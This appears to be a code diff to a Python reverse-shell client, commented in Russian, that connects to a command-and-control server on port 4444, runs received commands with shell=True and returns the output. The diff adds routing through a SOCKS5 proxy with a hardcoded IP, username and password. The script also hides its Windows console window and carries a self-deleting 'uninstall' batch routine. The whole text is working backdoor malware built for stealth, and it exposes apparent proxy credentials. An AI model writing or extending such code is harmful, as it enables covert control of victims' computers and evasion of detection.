@@ -2,16 +2,27 @@ import socket
 import subprocess
 import os
 import sys
-import shutil
+import time
+import socks # Библиотека PySocks
 
-# Замени на свой IP (внешний или локальный)
-C2_IP = "127.0.0.1" 
+# Настройки прокси (взял первый из твоих)
+PROXY_IP = "176.53.141.25"
+PROXY_PORT = 8000
+PROXY_USER = "RH52Yn"
+PROXY_PASS = "mZQrKo"
+
+# Настройки сервера (куда стучится клиент)
+C2_IP = "127.0.0.1" # Замени на свой IP
 C2_PORT = 4444
 
 def connect():
     while True:
         try:
-            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            # Создаем сокет через прокси
+            s = socks.socksocket()
+            s.set_proxy(socks.SOCKS5, PROXY_IP, PROXY_PORT, username=PROXY_USER, password=PROXY_PASS)
+            
+            # Подключаемся к серверу
             s.connect((C2_IP, C2_PORT))
             
             while True:
@@ -19,16 +30,13 @@ def connect():
                 if not data:
                     break
                 
-                # Спец-команды для самоудаления
                 if data.strip() == "uninstall":
-                    # Скрипт самоудаления
                     bat_path = os.path.join(os.environ['TEMP'], "cleanup.bat")
                     with open(bat_path, "w") as bat:
                         bat.write(f"@echo off\nping 127.0.0.1 -n 3 > nul\ndel /f /q {sys.executable}\ndel %~f0")
                     subprocess.Popen(bat_path, shell=True)
                     sys.exit()
 
-                # Выполнение обычной команды
                 try:
                     output = subprocess.check_output(data, shell=True, stderr=subprocess.STDOUT, timeout=10)
                     s.send(output)
@@ -38,11 +46,9 @@ def connect():
                     s.send(str(e).encode('utf-8'))
                     
         except Exception:
-            import time
-            time.sleep(5) # Ждем и переподключаемся, если связь упала
+            time.sleep(5) # Ждем и переподключаемся
 
 if __name__ == "__main__":
-    # Прячем консоль (только для Windows)
     if sys.platform == "win32":
         import ctypes
         ctypes.windll.user32.ShowWindow(ctypes.windll.kernel32.GetConsoleWindow(), 0)
